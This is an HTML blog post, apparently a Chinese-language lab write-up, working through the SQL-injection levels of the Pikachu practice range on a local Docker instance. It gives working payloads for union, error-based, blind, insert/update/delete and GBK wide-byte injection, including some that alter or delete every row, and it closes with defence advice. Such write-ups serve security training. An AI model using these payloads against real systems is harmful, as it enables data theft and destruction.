@@ -1,0 +1,413 @@
+<!DOCTYPE html>
+<html>
+<head>
+  <meta charset="utf-8">
+  
+  
+  <title>Pikachu SQL-Inject | JMJ</title>
+  <meta name="viewport" content="width=device-width, initial-scale=1, shrink-to-fit=no">
+  <meta name="description" content="以下是 Pikachu 靶场的 SQL-Inject 部分的通关过程。">
+<meta property="og:type" content="article">
+<meta property="og:title" content="Pikachu SQL-Inject">
+<meta property="og:url" content="https://jmj-xyn.github.io/2026/11/26/ch5-5-pikachu-sqli/index.html">
+<meta property="og:site_name" content="JMJ">
+<meta property="og:description" content="以下是 Pikachu 靶场的 SQL-Inject 部分的通关过程。">
+<meta property="og:locale" content="zh_CN">
+<meta property="og:image" content="https://jmj-xyn.github.io/ch5_image_src_pikachu_sqli/SQLi_%E6%95%B0%E5%AD%97%E5%9E%8B_%E6%AD%A3%E5%B8%B8%E9%A1%B5%E9%9D%A2.png">
+<meta property="og:image" content="https://jmj-xyn.github.io/ch5_image_src_pikachu_sqli/SQLi_%E6%95%B0%E5%AD%97%E5%9E%8B_%E9%80%89%E6%8B%A9payload.png">
+<meta property="og:image" content="https://jmj-xyn.github.io/ch5_image_src_pikachu_sqli/SQLi_%E6%95%B0%E5%AD%97%E5%9E%8B_union%E7%BB%93%E6%9E%9C.png">
+<meta property="og:image" content="https://jmj-xyn.github.io/ch5_image_src_pikachu_sqli/SQLi_%E5%AD%97%E7%AC%A6%E5%9E%8B_%E6%AD%A3%E5%B8%B8%E6%9F%A5%E8%AF%A2.png">
+<meta property="og:image" content="https://jmj-xyn.github.io/ch5_image_src_pikachu_sqli/SQLi_%E5%AD%97%E7%AC%A6%E5%9E%8B_%E8%BE%93%E5%85%A5payload.png">
+<meta property="og:image" content="https://jmj-xyn.github.io/ch5_image_src_pikachu_sqli/SQLi_%E5%AD%97%E7%AC%A6%E5%9E%8B_union%E7%BB%93%E6%9E%9C.png">
+<meta property="og:image" content="https://jmj-xyn.github.io/ch5_image_src_pikachu_sqli/SQLi_%E6%90%9C%E7%B4%A2%E5%9E%8B_%E6%AD%A3%E5%B8%B8%E6%9F%A5%E8%AF%A2.png">
+<meta property="og:image" content="https://jmj-xyn.github.io/ch5_image_src_pikachu_sqli/SQLi_%E6%90%9C%E7%B4%A2%E5%9E%8B_union%E7%BB%93%E6%9E%9C.png">
+<meta property="og:image" content="https://jmj-xyn.github.io/ch5_image_src_pikachu_sqli/SQLi_xx%E5%9E%8B_%E8%BE%93%E5%85%A5payload.png">
+<meta property="og:image" content="https://jmj-xyn.github.io/ch5_image_src_pikachu_sqli/SQLi_xx%E5%9E%8B_union%E7%BB%93%E6%9E%9C.png">
+<meta property="og:image" content="https://jmj-xyn.github.io/ch5_image_src_pikachu_sqli/SQLi_insert_%E6%B3%A8%E5%86%8Cpayload.png">
+<meta property="og:image" content="https://jmj-xyn.github.io/ch5_image_src_pikachu_sqli/SQLi_insert_%E6%B3%A8%E5%86%8C%E6%88%90%E5%8A%9F.png">
+<meta property="og:image" content="https://jmj-xyn.github.io/ch5_image_src_pikachu_sqli/SQLi_insert_%E7%99%BB%E5%BD%95%E5%90%8E%E8%B5%84%E6%96%99.png">
+<meta property="og:image" content="https://jmj-xyn.github.io/ch5_image_src_pikachu_sqli/SQLi_update_%E4%BF%AE%E6%94%B9payload.png">
+<meta property="og:image" content="https://jmj-xyn.github.io/ch5_image_src_pikachu_sqli/SQLi_update_%E4%BF%AE%E6%94%B9%E5%90%8E%E8%B5%84%E6%96%99.png">
+<meta property="og:image" content="https://jmj-xyn.github.io/ch5_image_src_pikachu_sqli/SQLi_delete_%E5%88%A0%E9%99%A4%E5%89%8D%E7%95%99%E8%A8%80.png">
+<meta property="og:image" content="https://jmj-xyn.github.io/ch5_image_src_pikachu_sqli/SQLi_delete_%E5%88%A0%E9%99%A4%E5%90%8E%E5%88%97%E8%A1%A8.png">
+<meta property="og:image" content="https://jmj-xyn.github.io/ch5_image_src_pikachu_sqli/SQLi_header_%E6%8A%A5%E9%94%99%E6%B3%A8%E5%85%A5.png">
+<meta property="og:image" content="https://jmj-xyn.github.io/ch5_image_src_pikachu_sqli/SQLi_blind_bool_%E6%AD%A3%E7%A1%AE.png">
+<meta property="og:image" content="https://jmj-xyn.github.io/ch5_image_src_pikachu_sqli/SQLi_blind_bool_%E9%94%99%E8%AF%AF.png">
+<meta property="og:image" content="https://jmj-xyn.github.io/ch5_image_src_pikachu_sqli/SQLi_blind_time_%E7%BB%93%E6%9E%9C.png">
+<meta property="og:image" content="https://jmj-xyn.github.io/ch5_image_src_pikachu_sqli/SQLi_%E5%AE%BD%E5%AD%97%E8%8A%82_%E7%BB%93%E6%9E%9C.png">
+<meta property="article:published_time" content="2026-11-26T11:10:00.000Z">
+<meta property="article:modified_time" content="2026-11-26T11:02:30.907Z">
+<meta property="article:author" content="JMJ">
+<meta property="article:tag" content="SQL注入">
+<meta name="twitter:card" content="summary">
+<meta name="twitter:image" content="https://jmj-xyn.github.io/ch5_image_src_pikachu_sqli/SQLi_%E6%95%B0%E5%AD%97%E5%9E%8B_%E6%AD%A3%E5%B8%B8%E9%A1%B5%E9%9D%A2.png">
+  
+    <link rel="alternate" href="/atom.xml" title="JMJ" type="application/atom+xml">
+  
+  
+    <link rel="shortcut icon" href="/favicon.png">
+  
+  
+  
+<link rel="stylesheet" href="/css/style.css">
+
+  
+    
+<link rel="stylesheet" href="/fancybox/jquery.fancybox.min.css">
+
+  
+  
+<link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/fork-awesome@1.2.0/css/fork-awesome.min.css">
+
+<meta name="generator" content="Hexo 8.1.2"></head>
+
+<body>
+  <div id="container">
+    <div id="wrap">
+      <header id="header">
+  <div id="banner"></div>
+  <div id="header-outer" class="outer">
+    <div id="header-title" class="inner">
+      <h1 id="logo-wrap">
+        <a href="/" id="logo">JMJ</a>
+      </h1>
+      
+    </div>
+    <div id="header-inner" class="inner">
+      <nav id="main-nav">
+        <a id="main-nav-toggle" class="nav-icon"><span class="fa fa-bars"></span></a>
+        
+          <a class="main-nav-link" href="/">Home</a>
+        
+          <a class="main-nav-link" href="/archives">Archives</a>
+        
+      </nav>
+      <nav id="sub-nav">
+        
+        
+          <a class="nav-icon" href="/atom.xml" title="RSS 订阅"><span class="fa fa-rss"></span></a>
+        
+        <a class="nav-icon nav-search-btn" title="搜索"><span class="fa fa-search"></span></a>
+      </nav>
+      <div id="search-form-wrap">
+        <form action="//google.com/search" method="get" accept-charset="UTF-8" class="search-form"><input type="search" name="q" class="search-form-input" placeholder="搜索"><button type="submit" class="search-form-submit">&#xF002;</button><input type="hidden" name="sitesearch" value="https://JMJ-xyn.github.io"></form>
+      </div>
+    </div>
+  </div>
+</header>
+
+      <div class="outer">
+        <section id="main"><article id="post-ch5-5-pikachu-sqli" class="h-entry article article-type-post" itemprop="blogPost" itemscope itemtype="https://schema.org/BlogPosting">
+  <div class="article-meta">
+    <a href="/2026/11/26/ch5-5-pikachu-sqli/" class="article-date">
+  <time class="dt-published" datetime="2026-11-26T11:10:00.000Z" itemprop="datePublished">2026-11-26</time>
+</a>
+    
+  </div>
+  <div class="article-inner">
+    
+    
+      <header class="article-header">
+        
+  
+    <h1 class="p-name article-title" itemprop="headline name">
+      Pikachu SQL-Inject
+    </h1>
+  
+
+      </header>
+    
+    <div class="e-content article-entry" itemprop="articleBody">
+      
+        <p>以下是 Pikachu 靶场的 SQL-Inject 部分的通关过程。</p>
+<span id="more"></span>
+
+<h1 id="实验环境信息"><a href="#实验环境信息" class="headerlink" title="实验环境信息"></a>实验环境信息</h1><ul>
+<li><strong>操作系统</strong>：Windows 11</li>
+<li><strong>靶场环境</strong>：Docker 部署的 Pikachu 容器（映射到本地 <code>http://127.0.0.1:8765</code>）</li>
+<li><strong>浏览器</strong>：Chrome</li>
+<li><strong>数据库</strong>：MySQL 8.0.26，库名 <code>pikachu</code></li>
+</ul>
+<hr>
+<p><em>(以下开始记录通关实战…)</em></p>
+<h1 id="实验过程"><a href="#实验过程" class="headerlink" title="实验过程"></a>实验过程</h1><h2 id="数字型注入-post"><a href="#数字型注入-post" class="headerlink" title="数字型注入(post)"></a>数字型注入(post)</h2><p>打开“数字型注入(post)”，页面让选择一个用户 ID，下拉框里只有 1 到 6。</p>
+<p><img src="/../ch5_image_src_pikachu_sqli/SQLi_%E6%95%B0%E5%AD%97%E5%9E%8B_%E6%AD%A3%E5%B8%B8%E9%A1%B5%E9%9D%A2.png" alt="数字型正常页面"></p>
+<p>先选一个正常 ID，确认页面会返回对应用户名和邮箱。后端 SQL 大致是：</p>
+<figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">select</span> username,email <span class="keyword">from</span> <span class="keyword">member</span> <span class="keyword">where</span> id<span class="operator">=</span>$id</span><br></pre></td></tr></table></figure>
+
+<p><code>$id</code> 没有引号包裹，属于数字型注入。下拉框的限制只是前端的，用 F12 给 <code>&lt;select&gt;</code> 追加一个 option，value 和显示文本都写成 payload：</p>
+<figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="number">-1</span> <span class="keyword">union</span> <span class="keyword">select</span> database(),<span class="keyword">user</span>()</span><br></pre></td></tr></table></figure>
+
+<p><img src="/../ch5_image_src_pikachu_sqli/SQLi_%E6%95%B0%E5%AD%97%E5%9E%8B_%E9%80%89%E6%8B%A9payload.png" alt="数字型选择payload"></p>
+<p><code>-1</code> 让原查询查不到数据，<code>union select</code> 再拼上两列，页面就把库名和数据库用户回显出来了。</p>
+<p><img src="/../ch5_image_src_pikachu_sqli/SQLi_%E6%95%B0%E5%AD%97%E5%9E%8B_union%E7%BB%93%E6%9E%9C.png" alt="数字型union结果"></p>
+<p>结果是 <code>hello,pikachu</code> 和 <code>your email is: root@localhost</code>，说明当前库是 <code>pikachu</code>，数据库账号是 <code>root</code>。实际测试时也可以直接抓包改 <code>id</code> 参数，不一定要改下拉框。</p>
+<h2 id="字符型注入-get"><a href="#字符型注入-get" class="headerlink" title="字符型注入(get)"></a>字符型注入(get)</h2><p>打开“字符型注入(get)”，正常输入 <code>vince</code> 查询。</p>
+<p><img src="/../ch5_image_src_pikachu_sqli/SQLi_%E5%AD%97%E7%AC%A6%E5%9E%8B_%E6%AD%A3%E5%B8%B8%E6%9F%A5%E8%AF%A2.png" alt="字符型正常查询"></p>
+<p>后端 SQL 是：</p>
+<figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">select</span> id,email <span class="keyword">from</span> <span class="keyword">member</span> <span class="keyword">where</span> username<span class="operator">=</span><span class="string">&#x27;$name&#x27;</span></span><br></pre></td></tr></table></figure>
+
+<p>输入单引号会破坏 SQL 结构，所以这里要先闭合引号，再 union 两列，最后把后面的单引号注释掉：</p>
+<figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">vince<span class="string">&#x27; union select database(),user()#</span></span><br></pre></td></tr></table></figure>
+
+<p><img src="/../ch5_image_src_pikachu_sqli/SQLi_%E5%AD%97%E7%AC%A6%E5%9E%8B_%E8%BE%93%E5%85%A5payload.png" alt="字符型输入payload"></p>
+<p>提交后页面返回：</p>
+<p><img src="/../ch5_image_src_pikachu_sqli/SQLi_%E5%AD%97%E7%AC%A6%E5%9E%8B_union%E7%BB%93%E6%9E%9C.png" alt="字符型union结果"></p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">your uid:pikachu</span><br><span class="line">your email is: root@localhost</span><br></pre></td></tr></table></figure>
+
+<p>GET 请求里的 <code>#</code> 在 URL 中会被当成片段标识符，浏览器提交表单时会把它编码成 <code>%23</code>；手工构造 URL 时要注意这一点，或者用 <code>-- </code>（后面带空格）注释。</p>
+<h2 id="搜索型注入"><a href="#搜索型注入" class="headerlink" title="搜索型注入"></a>搜索型注入</h2><p>搜索型页面用 <code>like</code> 做模糊查询，后端 SQL 大致是：</p>
+<figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">select</span> username,id,email <span class="keyword">from</span> <span class="keyword">member</span> <span class="keyword">where</span> username <span class="keyword">like</span> <span class="string">&#x27;%$name%&#x27;</span></span><br></pre></td></tr></table></figure>
+
+<p>正常搜一个 <code>v</code>，会返回匹配的用户。</p>
+<p><img src="/../ch5_image_src_pikachu_sqli/SQLi_%E6%90%9C%E7%B4%A2%E5%9E%8B_%E6%AD%A3%E5%B8%B8%E6%9F%A5%E8%AF%A2.png" alt="搜索型正常查询"></p>
+<p>这里 <code>%</code> 本身是通配符，payload 要先把前面的 <code>%</code> 和引号闭合，再 union 三列：</p>
+<figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="operator">%</span><span class="string">&#x27; union select database(),user(),version()#</span></span><br></pre></td></tr></table></figure>
+
+<p><img src="/../ch5_image_src_pikachu_sqli/SQLi_%E6%90%9C%E7%B4%A2%E5%9E%8B_union%E7%BB%93%E6%9E%9C.png" alt="搜索型union结果"></p>
+<p>结果里除了原有的用户，多出一行：</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">username: pikachu</span><br><span class="line">uid: root@localhost</span><br><span class="line">email: 8.0.26-0ubuntu0.20.04.2</span><br></pre></td></tr></table></figure>
+
+<p>分别对应库名、数据库用户和 MySQL 版本。</p>
+<h2 id="xx型注入"><a href="#xx型注入" class="headerlink" title="xx型注入"></a>xx型注入</h2><p>xx 型的 SQL 在用户名外面多了一层括号：</p>
+<figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">select</span> id,email <span class="keyword">from</span> <span class="keyword">member</span> <span class="keyword">where</span> username<span class="operator">=</span>(<span class="string">&#x27;$name&#x27;</span>)</span><br></pre></td></tr></table></figure>
+
+<p>所以闭合方式变成 <code>&#39;)</code>：</p>
+<figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="string">&#x27;) union select database(),user()#</span></span><br></pre></td></tr></table></figure>
+
+<p><img src="/../ch5_image_src_pikachu_sqli/SQLi_xx%E5%9E%8B_%E8%BE%93%E5%85%A5payload.png" alt="xx型输入payload"></p>
+<p>提交后同样回显库名和用户。</p>
+<p><img src="/../ch5_image_src_pikachu_sqli/SQLi_xx%E5%9E%8B_union%E7%BB%93%E6%9E%9C.png" alt="xx型union结果"></p>
+<p>这一关说明闭合方式取决于 SQL 里变量周围的符号，遇到括号、<code>like</code>、<code>in</code> 等写法时要先判断上下文。</p>
+<h2 id="“insert-update”注入"><a href="#“insert-update”注入" class="headerlink" title="“insert&#x2F;update”注入"></a>“insert&#x2F;update”注入</h2><p>这一关分注册和修改资料两个入口。</p>
+<p>先看注册，后端 SQL 是：</p>
+<figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">insert into</span> <span class="keyword">member</span>(username,pw,sex,phonenum,email,address)</span><br><span class="line"><span class="keyword">values</span>(<span class="string">&#x27;$username&#x27;</span>,md5(<span class="string">&#x27;$password&#x27;</span>),<span class="string">&#x27;$sex&#x27;</span>,<span class="string">&#x27;$phonenum&#x27;</span>,<span class="string">&#x27;$email&#x27;</span>,<span class="string">&#x27;$add&#x27;</span>)</span><br></pre></td></tr></table></figure>
+
+<p>用户名处可以闭合 values 并补上后面几列。用户名填：</p>
+<figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">hacker<span class="string">&#x27;,md5(&#x27;</span><span class="number">123</span><span class="string">&#x27;),database(),&#x27;</span><span class="number">1</span><span class="string">&#x27;,&#x27;</span><span class="number">1</span><span class="string">&#x27;,&#x27;</span><span class="number">1</span><span class="string">&#x27;)#</span></span><br></pre></td></tr></table></figure>
+
+<p>密码随便填，比如 <code>123</code>。</p>
+<p><img src="/../ch5_image_src_pikachu_sqli/SQLi_insert_%E6%B3%A8%E5%86%8Cpayload.png" alt="insert注册payload"></p>
+<p>提交后显示注册成功。</p>
+<p><img src="/../ch5_image_src_pikachu_sqli/SQLi_insert_%E6%B3%A8%E5%86%8C%E6%88%90%E5%8A%9F.png" alt="insert注册成功"></p>
+<p>这条 payload 实际插入的用户名是 <code>hacker</code>，密码字段的值是 <code>md5(&#39;123&#39;)</code> 的计算结果，性别被写成了 <code>database()</code> 的返回值。用 <code>hacker / 123</code> 登录，资料页的性别显示为 <code>pikachu</code>。</p>
+<p><img src="/../ch5_image_src_pikachu_sqli/SQLi_insert_%E7%99%BB%E5%BD%95%E5%90%8E%E8%B5%84%E6%96%99.png" alt="insert登录后资料"></p>
+<p>再看修改资料。登录 <code>vince / 123456</code> 后进入编辑页，后端 SQL 是：</p>
+<figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">update</span> <span class="keyword">member</span> <span class="keyword">set</span> sex<span class="operator">=</span><span class="string">&#x27;$sex&#x27;</span>,phonenum<span class="operator">=</span><span class="string">&#x27;$phonenum&#x27;</span>,</span><br><span class="line">address<span class="operator">=</span><span class="string">&#x27;$add&#x27;</span>,email<span class="operator">=</span><span class="string">&#x27;$email&#x27;</span> <span class="keyword">where</span> username<span class="operator">=</span><span class="string">&#x27;...&#x27;</span></span><br></pre></td></tr></table></figure>
+
+<p>在性别处填：</p>
+<figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">boy<span class="string">&#x27;,phonenum=database()#</span></span><br></pre></td></tr></table></figure>
+
+<p><img src="/../ch5_image_src_pikachu_sqli/SQLi_update_%E4%BF%AE%E6%94%B9payload.png" alt="update修改payload"></p>
+<p>提交后手机号变成了 <code>pikachu</code>。</p>
+<p><img src="/../ch5_image_src_pikachu_sqli/SQLi_update_%E4%BF%AE%E6%94%B9%E5%90%8E%E8%B5%84%E6%96%99.png" alt="update修改后资料"></p>
+<p>页面同时提示“修改失败，请重试”。原因是 <code>#</code> 把后面的 <code>where username=&#39;vince&#39;</code> 也注释掉了，这条 update 实际更新了 <code>member</code> 表的所有行，<code>mysqli_affected_rows()</code> 返回 7；服务端只把 1 或 0 当成成功，所以进入了失败分支。数据其实已经更新，包括 vince 在内的所有用户手机号都变成了 <code>pikachu</code>，这个提示是误报。</p>
+<h2 id="“delete”注入"><a href="#“delete”注入" class="headerlink" title="“delete”注入"></a>“delete”注入</h2><p>删除接口的 SQL 是：</p>
+<figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">delete</span> <span class="keyword">from</span> message <span class="keyword">where</span> id<span class="operator">=</span>$id</span><br></pre></td></tr></table></figure>
+
+<p>先发两条留言。</p>
+<p><img src="/../ch5_image_src_pikachu_sqli/SQLi_delete_%E5%88%A0%E9%99%A4%E5%89%8D%E7%95%99%E8%A8%80.png" alt="delete删除前留言"></p>
+<p>然后把 <code>id</code> 改成：</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">1 or 1=1</span><br></pre></td></tr></table></figure>
+
+<p>访问：</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">http://127.0.0.1:8765/vul/sqli/sqli_del.php?id=1%20or%201=1</span><br></pre></td></tr></table></figure>
+
+<p>两条留言都被删除了。</p>
+<p><img src="/../ch5_image_src_pikachu_sqli/SQLi_delete_%E5%88%A0%E9%99%A4%E5%90%8E%E5%88%97%E8%A1%A8.png" alt="delete删除后列表"></p>
+<p>页面显示“删除失败,检查下数据库是不是挂了”，同样是因为 <code>affected_rows</code> 不等于 1：一次删了两行，进入了 else 分支。这个提示不影响删除结果。</p>
+<h2 id="“http-header”注入"><a href="#“http-header”注入" class="headerlink" title="“http header”注入"></a>“http header”注入</h2><p>这一关把 HTTP 请求头写进数据库。先用 <code>admin / 123456</code> 登录。</p>
+<p>登录后访问 <code>sqli_header.php</code>，用 Burp 或浏览器插件把 <code>User-Agent</code> 改成：</p>
+<figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">x<span class="string">&#x27; or updatexml(1,concat(0x7e,database()),1) or &#x27;</span></span><br></pre></td></tr></table></figure>
+
+<p>这里用 <code>updatexml</code> 报错注入，<code>0x7e</code> 是 <code>~</code>，用来把库名夹在错误信息里。</p>
+<p><img src="/../ch5_image_src_pikachu_sqli/SQLi_header_%E6%8A%A5%E9%94%99%E6%B3%A8%E5%85%A5.png" alt="header报错注入"></p>
+<p>页面直接报出：</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">XPATH syntax error: &#x27;~pikachu&#x27;</span><br></pre></td></tr></table></figure>
+
+<p>说明 <code>User-Agent</code> 被原样拼进了 <code>insert</code> 语句。除了 UA，<code>Accept</code>、<code>Referer</code>、<code>X-Forwarded-For</code> 这类请求头如果被记录到数据库，也都可能成为注入点。</p>
+<h2 id="盲注-base-on-boolean"><a href="#盲注-base-on-boolean" class="headerlink" title="盲注(base on boolean)"></a>盲注(base on boolean)</h2><p>布尔盲注页面不会直接回显查询结果，只能根据“存在&#x2F;不存在”判断条件真假。正常输入 <code>vince</code> 会返回用户信息。</p>
+<p><img src="/../ch5_image_src_pikachu_sqli/SQLi_blind_bool_%E6%AD%A3%E7%A1%AE.png" alt="布尔盲注正确"></p>
+<p>payload：</p>
+<figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">vince<span class="string">&#x27; and substr(database(),1,1)=&#x27;</span>p<span class="string">&#x27;#</span></span><br></pre></td></tr></table></figure>
+
+<p><code>substr(database(),1,1)</code> 取库名第一个字符，判断是不是 <code>p</code>。条件为真时页面返回 vince 的资料，说明猜测正确。</p>
+<p>把 <code>&#39;p&#39;</code> 改成 <code>&#39;x&#39;</code>，页面提示用户名不存在。</p>
+<p><img src="/../ch5_image_src_pikachu_sqli/SQLi_blind_bool_%E9%94%99%E8%AF%AF.png" alt="布尔盲注错误"></p>
+<p>这样就能按字符逐位猜出库名、表名、字段名和数据。手工猜效率很低，实际测试一般会写脚本或直接用 sqlmap。</p>
+<h2 id="盲注-base-on-time"><a href="#盲注-base-on-time" class="headerlink" title="盲注(base on time)"></a>盲注(base on time)</h2><p>时间盲注连“存在&#x2F;不存在”的回显都没有，只能靠响应时间判断。payload：</p>
+<figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">vince<span class="string">&#x27; and if(substr(database(),1,1)=&#x27;</span>p<span class="string">&#x27;,sleep(3),0)#</span></span><br></pre></td></tr></table></figure>
+
+<p>条件为真时执行 <code>sleep(3)</code>，条件为假时立即返回。实测响应延迟约 3.5 秒，说明库名第一个字符是 <code>p</code>。</p>
+<p><img src="/../ch5_image_src_pikachu_sqli/SQLi_blind_time_%E7%BB%93%E6%9E%9C.png" alt="时间盲注结果"></p>
+<p>时间盲注适合页面完全无回显的场景，但受网络波动影响，通常要多次测试取平均。</p>
+<h2 id="宽字节注入"><a href="#宽字节注入" class="headerlink" title="宽字节注入"></a>宽字节注入</h2><p>宽字节注入发生在数据库使用 GBK 等宽字符集，并且 PHP 用 <code>addslashes</code> &#x2F; <code>mysqli_real_escape_string</code> 转义的时候。这一关的代码先设置：</p>
+<figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">set</span> character_set_client<span class="operator">=</span>gbk</span><br></pre></td></tr></table></figure>
+
+<p>然后对输入做 <code>escape()</code>，再拼进：</p>
+<figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">select</span> id,email <span class="keyword">from</span> <span class="keyword">member</span> <span class="keyword">where</span> username<span class="operator">=</span><span class="string">&#x27;$name&#x27;</span></span><br></pre></td></tr></table></figure>
+
+<p>正常输入 <code>%df%27</code>，<code>escape()</code> 会在单引号前加反斜杠，变成 <code>%df%5c%27</code>。但在 GBK 编码里，<code>%df%5c</code> 会被解析成一个合法的双字节汉字，反斜杠被“吃掉”，后面的单引号就恢复成了普通引号，从而闭合 SQL。</p>
+<p>payload：</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">%df%27 union select database(),user()%23</span><br></pre></td></tr></table></figure>
+
+<p>浏览器表单会把 <code>%</code> 再编码一次，所以不能直接填在输入框里。用 fetch 发原始 body：</p>
+<figure class="highlight javascript"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line"><span class="title function_">fetch</span>(<span class="string">&#x27;/vul/sqli/sqli_widebyte.php&#x27;</span>, &#123;</span><br><span class="line">  <span class="attr">method</span>: <span class="string">&#x27;POST&#x27;</span>,</span><br><span class="line">  <span class="attr">headers</span>: &#123;<span class="string">&#x27;Content-Type&#x27;</span>: <span class="string">&#x27;application/x-www-form-urlencoded&#x27;</span>&#125;,</span><br><span class="line">  <span class="attr">body</span>: <span class="string">&#x27;name=%df%27%20union%20select%20database(),user()%23&amp;submit=submit&#x27;</span></span><br><span class="line">&#125;)</span><br></pre></td></tr></table></figure>
+
+<p><img src="/../ch5_image_src_pikachu_sqli/SQLi_%E5%AE%BD%E5%AD%97%E8%8A%82_%E7%BB%93%E6%9E%9C.png" alt="宽字节注入结果"></p>
+<p>页面返回 <code>your uid:pikachu</code> 和 <code>your email is: root@localhost</code>，宽字节注入成功。</p>
+<h2 id="防御建议"><a href="#防御建议" class="headerlink" title="防御建议"></a>防御建议</h2><ul>
+<li>所有 SQL 都用预处理语句（PDO 或 mysqli 的 <code>prepare</code> &#x2F; <code>bind_param</code>），不要把用户输入拼进 SQL。</li>
+<li>表名、字段名、排序方向这类不能用占位符的地方，用白名单校验。</li>
+<li>数据库账号最小权限，Web 应用不要用 <code>root</code> 连库。</li>
+<li>生产环境关闭详细报错，避免报错注入直接回显库名、版本等信息。</li>
+<li>对输入做类型校验只能作为辅助，不能替代参数化查询。</li>
+</ul>
+
+      
+    </div>
+    <footer class="article-footer">
+      <a data-url="https://jmj-xyn.github.io/2026/11/26/ch5-5-pikachu-sqli/" data-id="cuid1Im7KVbTAlVN3kllkE6Pl" data-title="Pikachu SQL-Inject" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      
+      
+      
+  <ul class="article-tag-list" itemprop="keywords"><li class="article-tag-list-item"><a class="article-tag-list-link" href="/tags/SQL%E6%B3%A8%E5%85%A5/" rel="tag">SQL注入</a></li></ul>
+
+    </footer>
+  </div>
+  
+    
+<nav id="article-nav">
+  
+    <a href="/2026/12/02/ch5-6-pikachu-rce/" id="article-nav-newer" class="article-nav-link-wrap">
+      <strong class="article-nav-caption">前一篇</strong>
+      <div class="article-nav-title">
+        
+          Pikachu RCE
+        
+      </div>
+    </a>
+  
+  
+    <a href="/2026/11/26/ch5-4-pikachu-csrf/" id="article-nav-older" class="article-nav-link-wrap">
+      <strong class="article-nav-caption">后一篇</strong>
+      <div class="article-nav-title">Pikachu CSRF</div>
+    </a>
+  
+</nav>
+
+  
+</article>
+
+
+</section>
+        
+          <aside id="sidebar">
+  
+    
+
+  
+    
+  <div class="widget-wrap">
+    <h3 class="widget-title">标签</h3>
+    <div class="widget">
+      <ul class="tag-list" itemprop="keywords"><li class="tag-list-item"><a class="tag-list-link" href="/tags/CSRF/" rel="tag">CSRF</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/RCE/" rel="tag">RCE</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/SQL%E6%B3%A8%E5%85%A5/" rel="tag">SQL注入</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/XSS/" rel="tag">XSS</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E6%96%87%E4%BB%B6%E5%8C%85%E5%90%AB/" rel="tag">文件包含</a></li></ul>
+    </div>
+  </div>
+
+
+  
+    
+  <div class="widget-wrap">
+    <h3 class="widget-title">标签云</h3>
+    <div class="widget tagcloud">
+      <a href="/tags/CSRF/" style="font-size: 10px;">CSRF</a> <a href="/tags/RCE/" style="font-size: 10px;">RCE</a> <a href="/tags/SQL%E6%B3%A8%E5%85%A5/" style="font-size: 10px;">SQL注入</a> <a href="/tags/XSS/" style="font-size: 10px;">XSS</a> <a href="/tags/%E6%96%87%E4%BB%B6%E5%8C%85%E5%90%AB/" style="font-size: 10px;">文件包含</a>
+    </div>
+  </div>
+
+  
+    
+  <div class="widget-wrap">
+    <h3 class="widget-title">归档</h3>
+    <div class="widget">
+      <ul class="archive-list"><li class="archive-list-item"><a class="archive-list-link" href="/archives/2026/12/">十二月 2026</a></li><li class="archive-list-item"><a class="archive-list-link" href="/archives/2026/11/">十一月 2026</a></li><li class="archive-list-item"><a class="archive-list-link" href="/archives/2026/10/">十月 2026</a></li></ul>
+    </div>
+  </div>
+
+
+  
+    
+  <div class="widget-wrap">
+    <h3 class="widget-title">最新文章</h3>
